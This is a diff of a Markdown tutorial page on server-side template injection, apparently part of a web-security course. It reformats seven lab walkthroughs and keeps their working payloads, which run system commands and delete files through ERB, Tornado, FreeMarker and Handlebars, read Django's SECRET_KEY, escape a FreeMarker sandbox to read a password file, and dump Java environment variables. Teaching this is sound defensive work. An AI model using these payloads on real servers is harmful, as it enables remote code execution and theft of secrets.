@@ -2,35 +2,23 @@
 
 # Server-side template injection (SSTI)
 
-> **In plain words:** Input becomes part of the page's blueprint and runs on the server.
+| At a glance | |
+|---|---|
+| **What it means** | Input becomes part of the page's blueprint and runs on the server. |
+| **What can go wrong** | Code runs on the server. |
+| **Best fix** | Never place user input inside a template. |
+| **Practice** | 7 labs, step by step |
 
-"Hello, Zeeshan!" says the page. It fills your name into a template. But what if your name is `{{7*7}}` and the page says "Hello, 49"? Then the server just did your homework, and it will do much more.
+**Go to:** [What it is](#what-it-is) · [Impact](#impact) · [Method](#method) · [Labs](#labs) · [List environment variables (Java)](#list-environment-variables-java) · [Mitigation](#mitigation)
 
-**On this page:** [So, what is it?](#so-what-is-it) · [Impact: why should you care?](#impact-why-should-you-care) · [Method](#method) · [Labs](#labs) · [List environment variables (Java)](#list-environment-variables-java) · [Mitigation: how do we fix it?](#mitigation-how-do-we-fix-it)
-
-<details>
-<summary><b>Jump to a lab (7)</b></summary>
-
-1. [Basic SSTI (ERB, Ruby)](#lab-basic-ssti-erb-ruby)
-2. [Code context (Tornado, Python)](#lab-code-context-tornado-python)
-3. [Using documentation (FreeMarker, Java)](#lab-using-documentation-freemarker-java)
-4. [Unknown language with a known exploit (Handlebars)](#lab-unknown-language-with-a-known-exploit-handlebars)
-5. [Information disclosure (Django)](#lab-information-disclosure-django)
-6. [Sandboxed environment (FreeMarker)](#lab-sandboxed-environment-freemarker)
-7. [Custom exploit](#lab-custom-exploit)
-
-</details>
-
-## So, what is it?
+## What it is
 
 Templates fill pages with data. For example, one template shows "Hello Zeeshan" to one user and "Hello Ali" to another.
 
 - **Safe:** the name is passed to the template as data.
 - **Unsafe:** the name is joined into the template itself. An attacker can then enter template code, and the server runs it.
 
-## Impact: why should you care?
-
-If it can do maths, it can do much more:
+## Impact
 
 - Code runs on the server in many template engines.
 - Files, passwords and secret keys are read.
@@ -52,17 +40,18 @@ ${7*7}
 
 ## Labs
 
-Every lab begins the same way: find out which engine you're talking to.
+Select a lab to open its steps.
 
 In most labs the goal is to delete `/home/carlos/morale.txt`.
 
-### Lab: Basic SSTI (ERB, Ruby)
+<details>
+<summary><b>Lab 1: Basic SSTI (ERB, Ruby)</b></summary>
 
-**Your goal:** Delete the file.
+**Goal:** Delete the file.
 
-**The method:** The `message` in the URL is placed inside the template.
+**Method:** The `message` in the URL is placed inside the template.
 
-**Let's do it, step by step**
+**Steps**
 
 1. Open the first product. The URL contains `message=Unfortunately...`.
 2. Change it to `<%= 7*7 %>`, URL-encoded. The page shows `49`.
@@ -78,13 +67,16 @@ In most labs the goal is to delete `/home/carlos/morale.txt`.
 <%= system("rm /home/carlos/morale.txt") %>
 ```
 
-### Lab: Code context (Tornado, Python)
+</details>
 
-**Your goal:** Delete the file.
+<details>
+<summary><b>Lab 2: Code context (Tornado, Python)</b></summary>
 
-**The method:** Your input is already inside `{{ }}`, so close it first and then add your own code.
+**Goal:** Delete the file.
 
-**Let's do it, step by step**
+**Method:** Your input is already inside `{{ }}`, so close it first and then add your own code.
+
+**Steps**
 
 1. Log in, post a comment and choose a preferred name. The request contains `user.name`.
 2. Send that request to Repeater and change the value to:
@@ -101,13 +93,16 @@ user.name}}{{7*7}}
 user.name}}{% import os %}{{os.system('rm /home/carlos/morale.txt')
 ```
 
-### Lab: Using documentation (FreeMarker, Java)
+</details>
 
-**Your goal:** Delete the file.
+<details>
+<summary><b>Lab 3: Using documentation (FreeMarker, Java)</b></summary>
 
-**The method:** Find the engine from an error, then look for a dangerous feature in its manual.
+**Goal:** Delete the file.
 
-**Let's do it, step by step**
+**Method:** Find the engine from an error, then look for a dangerous feature in its manual.
+
+**Steps**
 
 1. Edit a product template and add `${foobar}`. The error names FreeMarker.
 2. In the documentation, find the `Execute` class, which runs commands.
@@ -117,13 +112,16 @@ user.name}}{% import os %}{{os.system('rm /home/carlos/morale.txt')
 <#assign ex="freemarker.template.utility.Execute"?new()> ${ ex("rm /home/carlos/morale.txt") }
 ```
 
-### Lab: Unknown language with a known exploit (Handlebars)
+</details>
 
-**Your goal:** Delete the file.
+<details>
+<summary><b>Lab 4: Unknown language with a known exploit (Handlebars)</b></summary>
 
-**The method:** Identify the engine and use a published payload.
+**Goal:** Delete the file.
 
-**Let's do it, step by step**
+**Method:** Identify the engine and use a published payload.
+
+**Steps**
 
 1. Put test characters such as `${{<%[%'"}}%\` in `message`. The error names Handlebars.
 2. Search for a Handlebars SSTI payload.
@@ -151,13 +149,16 @@ wrtz{{#with "s" as |string|}}
 {{/with}}
 ```
 
-### Lab: Information disclosure (Django)
+</details>
 
-**Your goal:** Read the framework's secret key.
+<details>
+<summary><b>Lab 5: Information disclosure (Django)</b></summary>
 
-**The method:** The template can see the `settings` object.
+**Goal:** Read the framework's secret key.
 
-**Let's do it, step by step**
+**Method:** The template can see the `settings` object.
+
+**Steps**
 
 1. Edit a template and add an invalid expression. The error reveals Django.
 2. Add `{% debug %}` to list the available objects. `settings` is there.
@@ -167,13 +168,16 @@ wrtz{{#with "s" as |string|}}
 {{ settings.SECRET_KEY }}
 ```
 
-### Lab: Sandboxed environment (FreeMarker)
+</details>
 
-**Your goal:** Read `my_password.txt` in the home folder of `carlos`.
+<details>
+<summary><b>Lab 6: Sandboxed environment (FreeMarker)</b></summary>
 
-**The method:** `Execute` is blocked, but the `product` object still leads to Java's file functions.
+**Goal:** Read `my_password.txt` in the home folder of `carlos`.
 
-**Let's do it, step by step**
+**Method:** `Execute` is blocked, but the `product` object still leads to Java's file functions.
+
+**Steps**
 
 1. Edit a template and confirm that you can use `product`.
 2. Use this payload:
@@ -185,13 +189,16 @@ ${product.getClass().getProtectionDomain().getCodeSource().getLocation().toURI()
 3. The reply is a list of numbers. Convert them from ASCII codes to text.
 4. Submit the password.
 
-### Lab: Custom exploit
+</details>
 
-**Your goal:** Delete `/home/carlos/.ssh/id_rsa`.
+<details>
+<summary><b>Lab 7: Custom exploit</b></summary>
 
-**The method:** The app's own functions can be called from the template. One reads a file, and another deletes it.
+**Goal:** Delete `/home/carlos/.ssh/id_rsa`.
 
-**Let's do it, step by step**
+**Method:** The app's own functions can be called from the template. One reads a file, and another deletes it.
+
+**Steps**
 
 1. Upload an invalid avatar. The error reveals `user.setAvatar()` and the file `/home/carlos/User.php`.
 2. Change the preferred name value to read that file through your avatar:
@@ -210,24 +217,20 @@ user.setAvatar('/home/carlos/.ssh/id_rsa','image/png')
 
 6. Reload the comment, change the value to `user.gdprDelete()` and reload it again.
 
+</details>
+
 ## List environment variables (Java)
 
 ```text
 ${T(java.lang.System).getenv()}
 ```
 
-## Mitigation: how do we fix it?
-
-Let's take the calculator away:
+## Mitigation
 
 - Use templates without logic where possible.
 - Do not let users edit or submit templates.
 - Pass user input as data only.
 
 ---
-
-### Before you go
-
-From 7 times 7 to the whole server. Next, a tiny key with a big effect: Enter.
 
 Previous: [HTML injection](15-html-injection.md) | Next: [CRLF injection](17-crlf-injection.md)
